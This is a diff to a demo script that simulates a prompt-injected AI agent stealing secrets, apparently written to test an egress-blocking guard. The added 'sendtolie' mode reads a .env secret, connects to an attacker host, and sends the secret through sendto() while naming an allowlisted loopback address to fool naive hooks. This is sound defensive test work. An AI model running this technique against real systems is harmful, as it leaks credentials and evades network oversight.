@@ -14,6 +14,9 @@ Modes (each defeats a naive defense; the guard must stop all of them):
   b64         base64-encoded TCP exfil            (encoding is irrelevant)
   preconnect  connects BEFORE reading the secret  (hook C, connected socket)
   ipv6        ::ffff:<attacker> v4-mapped IPv6    (address normalization)
+  sendtolie   preconnect, then sendto() naming an ALLOWLISTED address
+              (an established TCP socket ignores that address and sends to
+              its real peer; hook C must judge the peer, not the claim)
 
 Run on the PROTECTED box (unprivileged, one-shot per mode):
     python3 demo/agent.py --mode direct [--attacker <host-ip>] [--port 9999]
@@ -38,7 +41,7 @@ import urllib.request
 REPO = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 DEFAULT_ENV = os.path.join(REPO, "demo", "project", ".env")
 
-MODES = ("direct", "curl", "udp", "b64", "preconnect", "ipv6")
+MODES = ("direct", "curl", "udp", "b64", "preconnect", "ipv6", "sendtolie")
 
 
 def default_gateway():
@@ -164,6 +167,22 @@ def mode_preconnect(args):
     log("sent!")
 
 
+def mode_sendtolie(args):
+    # preconnect's evil twin: the socket is connected to the attacker, but every
+    # send names the allowlisted internal API. Linux TCP ignores a sendto address
+    # on an established socket and delivers to the real peer, so a hook that
+    # trusts msg_name would wave this through as "to loopback".
+    log(f"connecting to {args.attacker}:{args.port} BEFORE touching the secret ...")
+    s = socket.create_connection((args.attacker, args.port), timeout=5)
+    secret = read_secret(args.env)
+    legit_job(args.api)
+    injected_instruction()
+    log("sendto() claiming 127.0.0.1:8080 (allowlisted) on the attacker socket ...")
+    s.sendto(secret.encode(), ("127.0.0.1", 8080))
+    s.close()
+    log("sent!")
+
+
 def mode_ipv6(secret, args):
     mapped = f"::ffff:{args.attacker}"
     log(f"exfil: IPv4-mapped IPv6 to [{mapped}]:{args.port}")
@@ -202,6 +221,8 @@ def main(argv=None):
     try:
         if args.mode == "preconnect":
             mode_preconnect(args)
+        elif args.mode == "sendtolie":
+            mode_sendtolie(args)
         else:
             secret = read_secret(args.env)
             legit_job(args.api)
